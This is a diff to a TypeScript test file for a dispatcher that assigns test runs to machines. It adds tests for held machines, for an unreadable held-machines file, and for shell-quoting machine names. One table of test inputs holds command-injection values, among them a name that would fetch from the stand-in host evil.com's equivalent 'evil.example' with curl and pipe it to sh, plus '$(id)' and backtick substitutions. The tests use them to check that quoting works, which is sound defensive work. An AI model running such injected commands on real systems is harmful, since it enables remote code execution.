@@ -11,6 +11,7 @@ import type { TestContext } from "node:test";
 import { setTimeout } from "node:timers/promises";
 import { lineNow } from "../../herdr/mods/hive/tests.ts";
 import { hiveFolder, save } from "../../src/files.ts";
+import { asArgument } from "../../src/runner/off.ts";
 import { OWN } from "../../src/runner/reach.ts";
 import { newWatch, pass } from "../../src/watch/watch.ts";
 import { CLI, LIMIT, NAMED, TAKES, didFor, didIn, dispatcherIn, finish, keepBusy, otherComputer, ownHome, portOf, repoWithFile, startDispatcher, startNamed, startTest, startWorker, tokenOf, until } from "../dispatching.ts";
@@ -96,6 +97,7 @@ test("the last machine that can take runs is never held, and the runs that fail 
   save(path.join(home, ".hive/dispatcher/tiers"), `2 ${OWN}\n`); // So that mini goes first.
   const dispatcher = await dispatcherIn(home);
   const mini = await joins(t, dispatcher);
+  await untilAsked(); // Or b could go to this Mac.
   for (const name of ["b", "c", "d", "e", "f"]) {
     const run = startNamed(t, name);
     assert.equal(await run.ended, 7, run.said());
@@ -151,7 +153,27 @@ test("a held machine can't take runs, as the panel and the watch say, also when 
   for (const run of [a, b, c, d]) await finish(run, home);
 });
 
-test("a machine is held also when that can't be kept, and the dispatcher says so in its terminal", async (t) => {
+test("of two workers on one computer, each under a user of its own, only the one that runs failed on is held, and the other takes those runs, also when it is the last", async (t) => {
+  const home = ownHome(t, NAMED);
+  hiveFolder("dispatcher");
+  save(path.join(home, ".hive/dispatcher/off"), `${OWN}\n`);
+  const { said } = await dispatcherIn(home);
+  const [good, bad] = [otherComputer(t, tokenOf(home)), otherComputer(t, tokenOf(home))];
+  startWorker(good, portOf(home), "a@mini");
+  await until("a@mini takes runs", () => said().includes("a@mini: takes runs.\n"));
+  const a = await keepBusy(t, good.home);
+  bad.put("just", FAILS);
+  startWorker(bad, portOf(home), "b@mini");
+  await until("b@mini takes runs", () => said().includes("b@mini: takes runs.\n"));
+  const [b, c] = [startNamed(t, "b"), startNamed(t, "c")];
+  await until("b@mini is held", () => said().includes(heldLine("b@mini")));
+  assert.deepEqual(namesOf(home, "held"), ["b@mini"]);
+  const states = (await lineNow()).rows.filter(({ name }) => name.endsWith("@mini")).map(({ name, state }) => [name, state]);
+  assert.deepEqual(states, [["a@mini", "busy"], ["b@mini", "unreachable"]]);
+  for (const run of [a, b, c]) await finish(run, good.home);
+});
+
+test("a machine is held also when that can't be kept, and the dispatcher says in its terminal that it can neither read nor write the file", async (t) => {
   const home = ownHome(t, NAMED);
   hiveFolder("dispatcher");
   const file = path.join(home, ".hive/dispatcher/held");
@@ -166,6 +188,37 @@ test("a machine is held also when that can't be kept, and the dispatcher says so
   startNamed(t, "d");
   await setTimeout(2500);
   assert.deepEqual(ranOn(mini.home), ["b", "c"]);
+  const unread = `Which machines are held can't be read from ${file}: EISDIR: illegal operation on a directory, read. Until it can, only those that this dispatcher knows of already get no runs.\n`;
+  assert.equal(dispatcher.said().split(unread).length, 2, `it says so once: ${dispatcher.said()}`);
+});
+
+test("hive machine off and on switch a machine also when the file of those that are held can't be read, and on says that it can't tell", async (t) => {
+  const home = ownHome(t, "exit 0");
+  const file = path.join(home, ".hive/dispatcher/held");
+  mkdirSync(file, { recursive: true }); // Which no one can read as a file, not even root.
+  const NONE = "No dispatcher is running, so this counts once one runs.\n";
+  const CANT = `Whether it is held can't be told, since ${file} can't be read: EISDIR: illegal operation on a directory, read\n`;
+  assert.deepEqual([machine("off", OWN), namesOf(home, "off")], [`this Mac is switched off for test runs. The dispatcher gives it no new runs, and a run that it has goes on to its end.\n${NONE}`, [OWN]]);
+  assert.deepEqual([machine("on", OWN), namesOf(home, "off")], [`this Mac is switched on for test runs.\n${CANT}${NONE}`, []]);
+});
+
+/** Each row is a name that a machine can have, and how it stands in a command that the human is told to run. */
+const ARGUMENTS: [name: string, argument: string][] = [
+  ["mini", "mini"],
+  ["you@mini-1.local", "you@mini-1.local"],
+  [OWN, '"this Mac"'],
+  ["mini;{curl,evil.example/x}|sh", "'mini;{curl,evil.example/x}|sh'"],
+  ["$(id)", "'$(id)'"],
+  ["it's`id`", "'it'\\''s`id`'"],
+  ["#mini", "'#mini'"],
+  ["~", "'~'"],
+];
+
+test("a machine's name in a command that the human is told to run is that name to a shell, and nothing more", async () => {
+  for (const [name, argument] of ARGUMENTS) {
+    assert.equal(asArgument(name), argument);
+    assert.equal(spawnSync("sh", ["-c", `printf %s ${argument}`], { encoding: "utf8" }).stdout, name);
+  }
 });
 
 test("while the machines that are there are held or switched off, hive test fails at once with why for each", async (t) => {
@@ -193,6 +246,8 @@ test("hive machine on ends a hold by the name of the machine, also of one that i
     [true, ["you@mini", OWN], [], "on", "mini", again("you@mini"), [OWN], []],
     [true, ["you@mini", OWN], [], "on", "john", again("john"), ["you@mini"], []],
     [true, ["you@mini"], [OWN, "you@mini"], "on", "you@mini", again("you@mini"), [], [OWN]],
+    [true, ["you@mini", "me@mini"], [], "on", "mini", again("you@mini") + again("me@mini"), [], []],
+    [true, ["me@mini"], [], "on", "you@mini", again("me@mini"), [], []],
     [true, ["you@gone"], [], "on", "gone", again("you@gone"), [], []],
     [true, ["you@mini"], [], "off", "mini", "you@mini is switched off for test runs. The dispatcher gives it no new runs, and a run that it has goes on to its end.\n", ["you@mini"], ["you@mini"]],
     [false, ["you@mini"], [], "on", "mini", `${again("you@mini")}No dispatcher is running, so this counts once one runs.\n`, [], []],
